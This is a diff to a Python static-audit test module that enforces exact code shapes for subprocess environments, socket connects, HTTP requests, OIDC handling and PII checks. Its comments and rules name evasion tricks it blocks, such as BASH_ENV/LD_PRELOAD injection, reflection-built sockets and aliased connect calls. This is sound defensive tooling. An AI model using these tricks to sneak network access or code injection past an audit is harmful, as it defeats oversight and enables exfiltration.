+                        allowed_env_load_ids.add(id(kw.value))
+                    else:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: canary62.py subprocess.run env= must pass exact `env` variable"
+                        )
+    if main_fn is not None:
+        env_assigns = [
+            n for n in ast.walk(main_fn)
+            if isinstance(n, ast.Assign)
+            and len(n.targets) == 1
+            and isinstance(n.targets[0], ast.Name)
+            and n.targets[0].id == "env"
+            and ast.unparse(n.value) == "dict(os.environ, TRANCHE_OUT=str(out))"
+        ]
+        if len(env_assigns) != 1 or _count_name_bindings(main_fn, "env") != 1:
+            findings.append(
+                f"{rel_posix}: main() must bind `env = dict(os.environ, TRANCHE_OUT=str(out))` strictly once (BASH_ENV refused)"
+            )
+        for node in ast.walk(main_fn):
+            if (
+                isinstance(node, ast.Name)
+                and isinstance(node.ctx, ast.Load)
+                and node.id == "env"
+                and id(node) not in allowed_env_load_ids
+            ):
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden mutation/extra Load of `env` in canary62.py"
                 )
     for node in ast.walk(tree):
         if (
@@ -4297,14 +4954,33 @@ def audit_canary62_source(source_text: str, rel_posix: str = "evals/tranche/cana
     if len(rc.args) > 1:
         findings.append(f"{rel_posix}:L{rc.lineno}: _reachable Request must not pass positional data/body")
     for kw in rc.keywords:
-        if kw.arg == "data" and not (isinstance(kw.value, ast.Constant) and kw.value.value is None):
+        if kw.arg is None:
+            findings.append(f"{rel_posix}:L{rc.lineno}: **kwargs forbidden in _reachable Request")
+        elif kw.arg == "data" and not (isinstance(kw.value, ast.Constant) and kw.value.value is None):
             findings.append(f"{rel_posix}:L{rc.lineno}: _reachable Request must not pass data=")
         elif kw.arg == "method":
             mvals, mdyn = _resolve_str_values(kw.value, str_env)
             if mdyn or mvals != {"GET"}:
                 findings.append(f"{rel_posix}:L{rc.lineno}: _reachable Request method must be GET")
+        elif kw.arg == "headers":
+            if ast.unparse(kw.value) != "{'Authorization': f'Bearer {key}'}":
+                findings.append(
+                    f"{rel_posix}:L{rc.lineno}: _reachable Request headers must be exact {{'Authorization': f'Bearer {{key}}'}}"
+                )
         elif kw.arg not in ("headers", "data", "method"):
             findings.append(f"{rel_posix}:L{rc.lineno}: unallowlisted Request kwarg {kw.arg!r}")
+    key_assigns = [
+        n for n in ast.walk(reachable_fn)
+        if isinstance(n, ast.Assign)
+        and len(n.targets) == 1
+        and isinstance(n.targets[0], ast.Name)
+        and n.targets[0].id == "key"
+        and ast.unparse(n.value) == "os.environ.get('FIREWORKS_API_KEY', '').strip()"
+    ]
+    if len(key_assigns) != 1 or _count_name_bindings(reachable_fn, "key") != 1:
+        findings.append(
+            f"{rel_posix}: _reachable() must bind `key = os.environ.get('FIREWORKS_API_KEY', '').strip()` strictly once"
+        )
 
     uc = urlopen_calls[0]
     if not (
@@ -4357,8 +5033,22 @@ def audit_alert_port_source(source_text: str, rel_posix: str = "packages/spine/o
     )
 
     allowed_socket_name_ids: set[int] = set()
+    ap_call_func_ids: set[int] = {id(n.func) for n in ast.walk(tree) if isinstance(n, ast.Call)}
     socket_calls = 0
+    connect_calls = 0
     for node in ast.walk(tree):
+        # Close B4.4 (`type(sock)(2, 1)` AF_INET construction via `type()` or `.__class__`)!
+        if isinstance(node, ast.Name) and isinstance(node.ctx, ast.Load) and node.id == "type":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden `type(...)` reflection in alert_port.py")
+        if isinstance(node, ast.Attribute) and node.attr == "__class__":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden `.__class__` reflection in alert_port.py")
+        if (
+            isinstance(node, ast.Attribute)
+            and isinstance(node.ctx, ast.Load)
+            and node.attr in ("connect", "connect_ex", "sendto", "sendmsg")
+            and id(node) not in ap_call_func_ids
+        ):
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden non-call reference .{node.attr} in alert_port.py")
         if isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
             if isinstance(node.func.value, ast.Name) and node.func.value.id == "socket":
                 if (
@@ -4376,6 +5066,19 @@ def audit_alert_port_source(source_text: str, rel_posix: str = "packages/spine/o
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: alert_port.py must only call socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)"
                     )
+            if node.func.attr in ("connect", "connect_ex", "sendto", "sendmsg"):
+                if node.func.attr != "connect":
+                    findings.append(f"{rel_posix}:L{node.lineno}: forbidden socket.{node.func.attr}() in alert_port.py")
+                else:
+                    connect_calls += 1
+                    if not (
+                        len(node.args) == 1
+                        and not node.keywords
+                        and ast.unparse(node.args[0]) == "self.path"
+                    ):
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: alert_port.py connect() must target self.path only"
+                        )
     # Refuse ANY other Load reference to `socket` (catches `s = socket`, `socket.create_connection`, etc.)
     for node in ast.walk(tree):
         if (
@@ -4385,8 +5088,10 @@ def audit_alert_port_source(source_text: str, rel_posix: str = "packages/spine/o
             and id(node) not in allowed_socket_name_ids
         ):
             findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted socket reference in alert_port.py")
-    if socket_calls == 0:
-        findings.append(f"{rel_posix}: expected audited socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)")
+    if socket_calls != 1 or connect_calls != 1:
+        findings.append(
+            f"{rel_posix}: expected exact 1 AF_UNIX socket + 1 self.path connect() (got {socket_calls}, {connect_calls})"
+        )
     return findings
 
 
@@ -4426,6 +5131,10 @@ def audit_wire_transport_source(source_text: str, rel_posix: str = "packages/spi
     wt_call_func_ids: set[int] = {id(n.func) for n in ast.walk(tree) if isinstance(n, ast.Call)}
     connect_calls = 0
     for node in ast.walk(tree):
+        if isinstance(node, ast.Name) and isinstance(node.ctx, ast.Load) and node.id == "type":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden `type(...)` reflection in wire_transport.py")
+        if isinstance(node, ast.Attribute) and node.attr == "__class__":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden `.__class__` reflection in wire_transport.py")
         # Forbid ANY non-call attribute load of connect/connect_ex/sendto/sendmsg (closes `c = s.connect; c(...)`)
         if (
             isinstance(node, ast.Attribute)
@@ -4628,6 +5337,8 @@ def audit_oidc_and_session_source(
     def _audit_session_scope(scope_node: ast.AST) -> None:
         prov_vars: set[str] = set()
         doc_vars: set[str] = set()
+        prov_assign_counts: dict[str, int] = {}
+        doc_assign_counts: dict[str, int] = {}
         # Collect only direct statements of this scope (nested defs get audited recursively too)
         for node in ast.walk(scope_node):
             if isinstance(node, ast.Assign) and isinstance(node.value, ast.Call):
@@ -4636,10 +5347,26 @@ def audit_oidc_and_session_source(
                     for t in node.targets:
                         if isinstance(t, ast.Name):
                             prov_vars.add(t.id)
+                            prov_assign_counts[t.id] = prov_assign_counts.get(t.id, 0) + 1
                 elif fsrc == "oidc.discover":
                     for t in node.targets:
                         if isinstance(t, ast.Name):
                             doc_vars.add(t.id)
+                            doc_assign_counts[t.id] = doc_assign_counts.get(t.id, 0) + 1
+
+        # P0-4 B4.5 & B4.6: Enforce exhaustive `_count_name_bindings` on BOTH `prov` and `doc`!
+        for pv, cnt in prov_assign_counts.items():
+            total = _count_name_bindings(scope_node, pv)
+            if total != cnt:
+                findings.append(
+                    f"{session_path}: OIDC provider variable {pv!r} rebound/shadowed (expected {cnt} bindings, found {total})"
+                )
+        for dv, cnt in doc_assign_counts.items():
+            total = _count_name_bindings(scope_node, dv)
+            if total != cnt:
+                findings.append(
+                    f"{session_path}: OIDC discovery doc variable {dv!r} rebound/shadowed (expected {cnt} bindings, found {total})"
+                )
 
         # Exhaustive Load-context invariant on `doc_vars`: `doc` may ONLY appear in Load context as:
         #   - `doc[...]` read (Subscript Load)
@@ -4680,6 +5407,10 @@ def audit_oidc_and_session_source(
                 )
             if isinstance(node, ast.Assign):
                 for t in node.targets:
+                    if isinstance(t, ast.Attribute) and isinstance(t.value, ast.Name) and t.value.id in prov_vars:
+                        findings.append(
+                            f"{session_path}:L{node.lineno}: forbidden attribute mutation on OIDC provider {t.value.id!r}"
+                        )
                     if isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id in doc_vars:
                         findings.append(
                             f"{session_path}:L{node.lineno}: forbidden mutation of OIDC discovery doc {t.value.id!r}"
@@ -4798,6 +5529,8 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
 
     if not auth_ok:
         findings.append(f"{rel_posix}: missing exact constant AUTHORITIES pair")
+    if _count_name_bindings(tree, "AUTHORITIES") != 1:
+        findings.append(f"{rel_posix}: AUTHORITIES must never be reassigned or shadowed")
     if not openssl_ok:
         findings.append(f"{rel_posix}: missing exact audited OPENSSL definition")
     openssl_bindings = _count_name_bindings(tree, "OPENSSL")
@@ -4811,6 +5544,27 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
 
     stamp_nodes = set(ast.walk(stamp_fn))
     main_nodes = set(ast.walk(main_if)) if main_if is not None else set()
+    # P0-4 B4.7: `endpoint` must NEVER be rebound inside `__main__` (strictly 1 binding in `for name, endpoint in AUTHORITIES:`)
+    # nor rebound inside `stamp()`!
+    if main_if is not None:
+        auth_loops = [
+            n for n in ast.walk(main_if)
+            if isinstance(n, ast.For)
+            and isinstance(n.iter, ast.Name)
+            and n.iter.id == "AUTHORITIES"
+            and isinstance(n.target, ast.Tuple)
+            and len(n.target.elts) == 2
+            and isinstance(n.target.elts[1], ast.Name)
+            and n.target.elts[1].id == "endpoint"
+        ]
+        if len(auth_loops) != 1 or _count_name_bindings(main_if, "endpoint") != 1:
+            findings.append(
+                f"{rel_posix}: __main__ must bind `endpoint` strictly once in `for name, endpoint in AUTHORITIES:`"
+            )
+    stamp_body_mod = ast.Module(body=stamp_fn.body, type_ignores=[])
+    for pname in ("endpoint", "tsq"):
+        if _count_name_bindings(stamp_body_mod, pname) != 0:
+            findings.append(f"{rel_posix}: stamp() must never rebind or shadow `{pname}`")
 
     for node in ast.walk(tree):
         if isinstance(node, ast.Name) and isinstance(node.ctx, ast.Load) and node.id == "urllib":
@@ -5000,6 +5754,80 @@ def audit_client_source(
         findings.append(
             f"{rel_posix}: stream_call() must load `cls` ONLY ONCE, strictly as `conn = cls(host, port, timeout=...)`"
         )
+
+    # 4. P0-4 B4.3: Pin `payload = json.dumps(body, allow_nan=False)`, `headers`, `body`, `path`,
+    #    and exact single `conn.request("POST", path, body=payload, headers={**headers, "accept": "text/event-stream"})`!
+    for param_name in ("body", "headers", "path"):
+        if _count_name_bindings(stream_body_mod, param_name) != 0:
+            findings.append(f"{rel_posix}: stream_call() must never rebind or shadow `{param_name}`")
+    payload_assigns = [
+        n for n in ast.walk(stream_fn)
+        if isinstance(n, ast.Assign)
+        and len(n.targets) == 1
+        and isinstance(n.targets[0], ast.Name)
+        and n.targets[0].id == "payload"
+        and ast.unparse(n.value) == "json.dumps(body, allow_nan=False)"
+    ]
+    if len(payload_assigns) != 1 or _count_name_bindings(stream_fn, "payload") != 1:
+        findings.append(
+            f"{rel_posix}: stream_call() must bind `payload = json.dumps(body, allow_nan=False)` strictly once"
+        )
+    req_calls = [
+        n for n in ast.walk(stream_fn)
+        if isinstance(n, ast.Call)
+        and isinstance(n.func, ast.Attribute)
+        and isinstance(n.func.value, ast.Name)
+        and n.func.value.id == "conn"
+        and n.func.attr == "request"
+    ]
+    for node in ast.walk(tree):
+        if (
+            isinstance(node, ast.Call)
+            and isinstance(node.func, ast.Attribute)
+            and node.func.attr in ("putrequest", "putheader", "endheaders", "send")
+        ):
+            findings.append(
+                f"{rel_posix}:L{node.lineno}: forbidden low-level HTTP framing call .{node.func.attr}() in client.py"
+            )
+    if len(req_calls) != 1:
+        findings.append(f"{rel_posix}: stream_call() must contain exact 1 conn.request() call (got {len(req_calls)})")
+    elif len(payload_assigns) == 1:
+        rc = req_calls[0]
+        rc_kw = {kw.arg: kw.value for kw in rc.keywords if kw.arg is not None}
+        if (
+            _has_star_args_or_kwargs(rc)
+            or len(rc.args) != 2
+            or not (isinstance(rc.args[0], ast.Constant) and rc.args[0].value == "POST")
+            or not (isinstance(rc.args[1], ast.Name) and rc.args[1].id == "path")
+            or set(rc_kw.keys()) != {"body", "headers"}
+            or not (isinstance(rc_kw["body"], ast.Name) and rc_kw["body"].id == "payload")
+            or ast.unparse(rc_kw["headers"]) != "{**headers, 'accept': 'text/event-stream'}"
+        ):
+            findings.append(
+                f"{rel_posix}:L{rc.lineno}: conn.request() must pass exact ('POST', path, body=payload, headers={{**headers, 'accept': 'text/event-stream'}})"
+            )
+        else:
+            # Verify `payload` loaded ONLY as `body=payload`, `body` loaded ONLY in `json.dumps(body, ...)`,
+            # and `headers` loaded ONLY in `headers={**headers, 'accept': 'text/event-stream'}`!
+            payload_loads = [
+                n for n in ast.walk(stream_fn)
+                if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == "payload"
+            ]
+            if len(payload_loads) != 1 or payload_loads[0] is not rc_kw["body"]:
+                findings.append(f"{rel_posix}: `payload` must be loaded ONLY ONCE as conn.request(body=payload)")
+            body_loads = [
+                n for n in ast.walk(stream_fn)
+                if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == "body"
+            ]
+            if len(body_loads) != 1 or body_loads[0] is not payload_assigns[0].value.args[0]:
+                findings.append(f"{rel_posix}: `body` must be loaded ONLY ONCE inside json.dumps(body, allow_nan=False)")
+            hdr_loads = [
+                n for n in ast.walk(stream_fn)
+                if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == "headers"
+            ]
+            hdr_dict_nodes = set(ast.walk(rc_kw["headers"]))
+            if len(hdr_loads) != 1 or hdr_loads[0] not in hdr_dict_nodes:
+                findings.append(f"{rel_posix}: `headers` must be loaded ONLY ONCE inside conn.request(headers=...)")
     return findings
 
 
@@ -5085,6 +5913,39 @@ def audit_statespec_shards_source(
         findings.append(
             f"{rel_posix}: run_shard() must load `command` ONLY ONCE, strictly as args[0] of subprocess.Popen(command, ...)"
         )
+    else:
+        pc = popen_calls[0]
+        if _has_star_args_or_kwargs(pc) or len(pc.args) != 1:
+            findings.append(f"{rel_posix}:L{pc.lineno}: subprocess.Popen() must pass exact 1 positional arg and zero *args/**kwargs")
+        allowed_popen_kws = frozenset({"cwd", "env", "stdout", "stderr", "text", "start_new_session"})
+        for kw in pc.keywords:
+            if kw.arg is None or kw.arg not in allowed_popen_kws:
+                findings.append(
+                    f"{rel_posix}:L{pc.lineno}: unallowlisted subprocess.Popen() kwarg {kw.arg!r} in run_shard()"
+                )
+    # Audit `env` in run_shard(): bound strictly once as `dict(os.environ, SPINE_TEST_WORKER=str(worker))`,
+    # never mutated except `env.pop('SPINE_TEST_RECEIPT_DIR', None)` (blocks BASH_ENV / LD_PRELOAD / PYTHONSTARTUP)!
+    env_assigns = [
+        n for n in ast.walk(run_shard_fn)
+        if isinstance(n, ast.Assign)
+        and len(n.targets) == 1
+        and isinstance(n.targets[0], ast.Name)
+        and n.targets[0].id == "env"
+        and ast.unparse(n.value) == "dict(os.environ, SPINE_TEST_WORKER=str(worker))"
+    ]
+    if len(env_assigns) != 1 or _count_name_bindings(run_shard_fn, "env") != 1:
+        findings.append(
+            f"{rel_posix}: run_shard() must bind `env = dict(os.environ, SPINE_TEST_WORKER=str(worker))` strictly once"
+        )
+    for node in ast.walk(run_shard_fn):
+        if isinstance(node, ast.Assign):
+            for t in node.targets:
+                if isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id == "env":
+                    findings.append(f"{rel_posix}:L{node.lineno}: forbidden mutation of env[...] in run_shard()")
+        elif isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
+            if isinstance(node.func.value, ast.Name) and node.func.value.id == "env":
+                if ast.unparse(node) != "env.pop('SPINE_TEST_RECEIPT_DIR', None)":
+                    findings.append(f"{rel_posix}:L{node.lineno}: forbidden call {ast.unparse(node)} in run_shard()")
     return findings
 
 
@@ -5098,6 +5959,27 @@ def audit_provider_source(
         tree = ast.parse(source_text, filename=rel_posix)
     except SyntaxError:
         return findings
+
+    # P0-4 B4.1 & B4.2: Pin module-level _HOST/_PATH/_VERSION AND total module-wide `stream_call` Load count == 2!
+    expected_prov_consts = {
+        "_HOST": "api.anthropic.com",
+        "_PATH": "/v1/messages",
+        "_VERSION": "2023-06-01",
+    }
+    for cname, expected_val in expected_prov_consts.items():
+        c_assigns = [
+            st for st in tree.body
+            if isinstance(st, ast.Assign)
+            and len(st.targets) == 1
+            and isinstance(st.targets[0], ast.Name)
+            and st.targets[0].id == cname
+            and isinstance(st.value, ast.Constant)
+            and st.value.value == expected_val
+        ]
+        if len(c_assigns) != 1 or _count_name_bindings(tree, cname) != 1:
+            findings.append(f"{rel_posix}: {cname} must be defined strictly once as {expected_val!r}")
+
+    allowed_stream_call_func_ids: set[int] = set()
 
     factory_rules: dict[str, tuple[frozenset[str], frozenset[str], frozenset[str]]] = {
         "make_anthropic_call": (
@@ -5121,6 +6003,25 @@ def audit_provider_source(
             findings.append(f"{rel_posix}: missing {fn_name}()")
             continue
 
+        # Pin host/port/path/tls defaults and forbid ANY rebinding inside the factory body (closes B4.2)!
+        fn_body_mod = ast.Module(body=fn.body, type_ignores=[])
+        kw_defaults = {
+            arg.arg: (ast.unparse(d) if d is not None else None)
+            for arg, d in zip(fn.args.kwonlyargs, fn.args.kw_defaults)
+        }
+        if fn_name == "make_anthropic_call":
+            if kw_defaults.get("host") != "_HOST" or kw_defaults.get("port") != "443" or kw_defaults.get("tls") != "True":
+                findings.append(f"{rel_posix}: make_anthropic_call defaults for host/port/tls drifted")
+            for pnm in ("host", "port", "tls"):
+                if _count_name_bindings(fn_body_mod, pnm) != 0:
+                    findings.append(f"{rel_posix}: make_anthropic_call must never rebind `{pnm}`")
+        else:
+            if kw_defaults.get("port") != "443" or kw_defaults.get("path") != "'/v1/chat/completions'" or kw_defaults.get("tls") != "True":
+                findings.append(f"{rel_posix}: make_openai_compat_call defaults for port/path/tls drifted")
+            for pnm in ("host", "port", "path", "tls"):
+                if _count_name_bindings(fn_body_mod, pnm) != 0:
+                    findings.append(f"{rel_posix}: make_openai_compat_call must never rebind `{pnm}`")
+
         # Collect exact allowed Load ids for `headers` and `body`:
         #   1. `stream_call(..., headers=headers, body=body, ...)` exact Name kwargs
         #   2. `body["system"] = ...` / `body["reasoning_effort"] = ...` Subscript(Store).value
@@ -5133,21 +6034,43 @@ def audit_provider_source(
             findings.append(f"{rel_posix}: {fn_name}() must contain exactly 1 stream_call() invocation")
         else:
             sc = stream_calls[0]
+            allowed_stream_call_func_ids.add(id(sc.func))
+            if sc.args or _has_star_args_or_kwargs(sc):
+                findings.append(f"{rel_posix}:L{sc.lineno}: {fn_name} stream_call() must use keyword args only (no *args/**kwargs)")
             kw_map = {kw.arg: kw.value for kw in sc.keywords if kw.arg}
+            expected_sc_args = (
+                {
+                    "host": "host", "port": "port", "path": "_PATH",
+                    "headers": "headers", "body": "body", "on_progress": "on_progress",
+                    "first_progress_seconds": "first_progress_seconds",
+                    "hard_timeout_seconds": "hard_timeout_seconds",
+                    "adapter": "ANTHROPIC", "tls": "tls",
+                }
+                if fn_name == "make_anthropic_call"
+                else {
+                    "host": "host", "port": "port", "path": "path",
+                    "headers": "headers", "body": "body", "on_progress": "on_progress",
+                    "first_progress_seconds": "first_progress_seconds",
+                    "hard_timeout_seconds": "hard_timeout_seconds",
+                    "adapter": "OPENAI_COMPAT", "tls": "tls",
+                }
+            )
+            if set(kw_map.keys()) != set(expected_sc_args.keys()):
+                findings.append(
+                    f"{rel_posix}:L{sc.lineno}: {fn_name} stream_call() kwargs drifted: {sorted(kw_map.keys())}"
+                )
+            for k_exp, v_exp in expected_sc_args.items():
+                val_node = kw_map.get(k_exp)
+                if val_node is None or ast.unparse(val_node) != v_exp:
+                    findings.append(
+                        f"{rel_posix}:L{sc.lineno}: {fn_name} stream_call() must pass exact `{k_exp}={v_exp}`"
+                    )
             h_node = kw_map.get("headers")
             b_node = kw_map.get("body")
             if isinstance(h_node, ast.Name) and h_node.id == "headers":
                 allowed_hb_load_ids.add(id(h_node))
-            else:
-                findings.append(
-                    f"{rel_posix}:L{sc.lineno}: {fn_name} stream_call() must pass exact `headers=headers`"
-                )
             if isinstance(b_node, ast.Name) and b_node.id == "body":
                 allowed_hb_load_ids.add(id(b_node))
-            else:
-                findings.append(
-                    f"{rel_posix}:L{sc.lineno}: {fn_name} stream_call() must pass exact `body=body`"
-                )
 
         audited_dict_assigns: dict[str, int] = {"headers": 0, "body": 0}
 
@@ -5251,6 +6174,153 @@ def audit_provider_source(
                 findings.append(
                     f"{rel_posix}:L{node.lineno}: forbidden Load reference to `{node.id}` in {fn_name}()"
                 )
+
+    # Module-wide exhaustive `stream_call` Load check (closes B4.1 secondary stream_call inside _turns() or any helper!):
+    all_stream_call_loads = [
+        n for n in ast.walk(tree)
+        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == "stream_call"
+    ]
+    if len(all_stream_call_loads) != 2 or {id(n) for n in all_stream_call_loads} != allowed_stream_call_func_ids:
+        findings.append(
+            f"{rel_posix}: module must reference `stream_call` ONLY at the 2 audited factory call sites (found {len(all_stream_call_loads)})"
+        )
+    return findings
+
+
+def audit_pipeline_pii_source(
+    source_text: str,
+    rel_posix: str = "packages/spine/understand/pipeline.py",
+) -> list[str]:
+    """Closed AST audit on `pipeline.py` PII boundary ordering (P0-4 B4.12).
+
+    Verifies:
+      1. `_round_prompts` enforces `assert_no_person_data(_pii_view(built), [])` unconditionally BEFORE `return built`.
+      2. `_run_pass` enforces `assert_no_person_data({} if lazy else _pii_view(prompts), input_refs)` unconditionally BEFORE `enter_understanding`.
+      3. `_run_pass` NEVER calls `prompts(...)` directly (lazy callables MUST flow through `_round_prompts`!).
+      4. Inside `_run_pass`'s `for round_ in ROUNDS:` loop, `built.update(_round_prompts(prompts, round_, claims))`
+         runs unconditionally at top-level of the loop body BEFORE the inner dispatch loop calling `_spawn(call, step, built[step], slot)`.
+      5. `_round_prompts` and `assert_no_person_data` are never shadowed or rebound.
+    """
+    findings: list[str] = []
+    try:
+        tree = ast.parse(source_text, filename=rel_posix)
+    except SyntaxError as exc:
+        return [f"{rel_posix}: syntax error ({exc})"]
+
+    if _count_name_bindings(tree, "_round_prompts") != 1:
+        findings.append(f"{rel_posix}: _round_prompts must be defined strictly once (never shadowed)")
+    if _count_name_bindings(tree, "assert_no_person_data") != 1:
+        findings.append(f"{rel_posix}: assert_no_person_data must be imported strictly once (never shadowed)")
+
+    expected_pipeline_pii_calls = {
+        "_round_prompts": ("assert_no_person_data(_pii_view(built), [])", "return built"),
+        "_run_pass": (
+            "assert_no_person_data({} if lazy else _pii_view(prompts), input_refs)",
+            "enter_understanding",
+        ),
+    }
+    fns: dict[str, ast.FunctionDef] = {}
+    for fn_name, (expected_call_src, must_precede_token) in expected_pipeline_pii_calls.items():
+        fn = next(
+            (n for n in tree.body if isinstance(n, ast.FunctionDef) and n.name == fn_name),
+            None,
+        )
+        if fn is None:
+            findings.append(f"{rel_posix}: missing {fn_name}()")
+            continue
+        fns[fn_name] = fn
+        pii_idx = None
+        after_idx = None
+        for idx_st, st in enumerate(fn.body):
+            if (
+                isinstance(st, ast.Expr)
+                and isinstance(st.value, ast.Call)
+                and ast.unparse(st.value) == expected_call_src
+            ):
+                pii_idx = idx_st
+            if must_precede_token in ast.unparse(st):
+                if after_idx is None:
+                    after_idx = idx_st
+        if pii_idx is None:
+            findings.append(f"{rel_posix}::{fn_name} missing unconditional top-level `{expected_call_src}`")
+        elif after_idx is None or pii_idx >= after_idx:
+            findings.append(f"{rel_posix}::{fn_name} must enforce assert_no_person_data BEFORE {must_precede_token}")
+
+    run_pass = fns.get("_run_pass")
+    if run_pass is not None:
+        # Forbid ANY direct call to `prompts(...)` inside `_run_pass` (closes B4.12!)
+        for node in ast.walk(run_pass):
+            if isinstance(node, ast.Call) and isinstance(node.func, ast.Name) and node.func.id == "prompts":
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: _run_pass must NEVER invoke prompts(...) directly (must flow through _round_prompts)"
+                )
+        # Verify the `for round_ in ROUNDS:` loop calls `built.update(_round_prompts(prompts, round_, claims))`
+        # unconditionally BEFORE any `_spawn(...)` call, and `_spawn` passes `built[step]`!
+        rounds_loops = [
+            st for st in run_pass.body
+            if isinstance(st, ast.For)
+            and isinstance(st.target, ast.Name)
+            and st.target.id == "round_"
+            and isinstance(st.iter, ast.Name)
+            and st.iter.id == "ROUNDS"
+        ]
+        if len(rounds_loops) != 1:
+            findings.append(f"{rel_posix}: _run_pass must contain exact 1 top-level `for round_ in ROUNDS:` loop")
+        else:
+            rl = rounds_loops[0]
+            rp_idx = None
+            spawn_idx = None
+            for idx_st, st in enumerate(rl.body):
+                if (
+                    isinstance(st, ast.Expr)
+                    and isinstance(st.value, ast.Call)
+                    and ast.unparse(st.value) == "built.update(_round_prompts(prompts, round_, claims))"
+                ):
+                    rp_idx = idx_st
+                if any(
+                    isinstance(n, ast.Call) and isinstance(n.func, ast.Name) and n.func.id == "_spawn"
+                    for n in ast.walk(st)
+                ):
+                    if spawn_idx is None:
+                        spawn_idx = idx_st
+            if rp_idx is None:
+                findings.append(
+                    f"{rel_posix}: `for round_ in ROUNDS:` missing unconditional `built.update(_round_prompts(prompts, round_, claims))`"
+                )
+            elif spawn_idx is None or rp_idx >= spawn_idx:
+                findings.append(
+                    f"{rel_posix}: `built.update(_round_prompts(...))` must run BEFORE `_spawn(...)`"
+                )
+            for node in ast.walk(run_pass):
+                if isinstance(node, ast.Call) and isinstance(node.func, ast.Name) and node.func.id == "_spawn":
+                    if not (len(node.args) >= 3 and ast.unparse(node.args[2]) == "built[step]"):
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: _spawn() must pass `built[step]` from `_round_prompts`"
+                        )
+    return findings
+
+
+def _scan_sourceless_bytecode_and_binaries(root: pathlib.Path, sub_dir: pathlib.Path) -> list[str]:
+    """Ban .pyc/.pyo/.so/.pyd/.dylib outside __pycache__ AND sourceless .pyc inside __pycache__ (P0-3 B3.8)."""
+    findings: list[str] = []
+    if not sub_dir.exists():
+        return findings
+    for p in sorted(sub_dir.rglob("*")):
+        if not p.is_file():
+            continue
+        rel = p.relative_to(root)
+        suf = p.suffix.lower()
+        if "__pycache__" in p.parts:
+            if suf in (".pyc", ".pyo"):
+                stem = p.name.split(".", 1)[0]
+                src_py = p.parent.parent / f"{stem}.py"
+                if not src_py.is_file():
+                    findings.append(f"{rel.as_posix()}: sourceless bytecode without matching {stem}.py")
+            elif suf in (".so", ".pyd", ".dylib"):
+                findings.append(f"{rel.as_posix()}: forbidden binary extension inside __pycache__")
+            continue
+        if suf in (".pyc", ".pyo", ".so", ".pyd", ".dylib"):
+            findings.append(f"{rel.as_posix()}: forbidden compiled/bytecode artifact outside __pycache__")
     return findings
 
 
@@ -5258,6 +6328,7 @@ def scan_packages_tree(root: pathlib.Path = REPO_ROOT) -> list[str]:
     findings: list[str] = []
     # Also forbid unexpected .pth / sitecustomize.py / usercustomize.py inside packages/
     pkg_dir = root / "packages"
+    findings.extend(_scan_sourceless_bytecode_and_binaries(root, pkg_dir))
     for bad in sorted(pkg_dir.rglob("*")):
         if not bad.is_file() or "__pycache__" in bad.parts:
             continue
@@ -5284,6 +6355,7 @@ def scan_evals_tree(root: pathlib.Path = REPO_ROOT) -> list[str]:
     findings: list[str] = []
     # Closed allowlist of ALL shell / executable non-Python scripts under evals/
     evals_dir = root / "evals"
+    findings.extend(_scan_sourceless_bytecode_and_binaries(root, evals_dir))
     if evals_dir.exists():
         for p in sorted(evals_dir.rglob("*")):
             if not p.is_file() or "__pycache__" in p.parts:
@@ -5303,6 +6375,17 @@ def scan_evals_tree(root: pathlib.Path = REPO_ROOT) -> list[str]:
             scan_python_source(
                 path.read_text(encoding="utf-8"),
                 rel_posix,
+                tree_kind="evals",
+                forbid_test_imports=True,
+            )
+        )
+    # P0-3 B4.13: `packages/spine/tests/corpus_harness.py` is imported by 3 eval modules; scan it!
+    corpus_harness_path = root / "packages" / "spine" / "tests" / "corpus_harness.py"
+    if corpus_harness_path.exists():
+        findings.extend(
+            scan_python_source(
+                corpus_harness_path.read_text(encoding="utf-8"),
+                "packages/spine/tests/corpus_harness.py",
                 tree_kind="evals",
                 forbid_test_imports=True,
             )
@@ -5729,49 +6812,15 @@ class TestRuntimeWireAndPipelineBoundaries(unittest.TestCase):
         self.assertNotIn(synth_phone, str(pii_ctx2.exception))
         assert_no_person_data({"u1": "Fictional reporter@example.edu +12025550142"}, [])
 
-        # 2. Prove `pipeline.py` calls `assert_no_person_data` UNCONDITIONALLY at top-level
-        #    of BOTH `_round_prompts` and `_run_pass` WITH REAL ARGUMENTS AND BEFORE DISPATCH/RETURN
-        #    (fails on `if False:` AND on neutered `assert_no_person_data({}, [])` AND on post-dispatch calls!).
-        pipe_tree = ast.parse(
-            (REPO_ROOT / "packages/spine/understand/pipeline.py").read_text(encoding="utf-8")
-        )
-        expected_pipeline_pii_calls = {
-            "_round_prompts": ("assert_no_person_data(_pii_view(built), [])", "return built"),
-            "_run_pass": (
-                "assert_no_person_data({} if lazy else _pii_view(prompts), input_refs)",
-                "enter_understanding",
+        # 2. Prove `pipeline.py` enforces `assert_no_person_data` UNCONDITIONALLY in BOTH
+        #    `_round_prompts` and `_run_pass` AND routes ALL lazy callables through `_round_prompts`
+        #    BEFORE `_spawn` (closes B4.12!).
+        self.assertEqual(
+            audit_pipeline_pii_source(
+                (REPO_ROOT / "packages/spine/understand/pipeline.py").read_text(encoding="utf-8")
             ),
-        }
-        for fn_name, (expected_call_src, must_precede_token) in expected_pipeline_pii_calls.items():
-            fn = next(
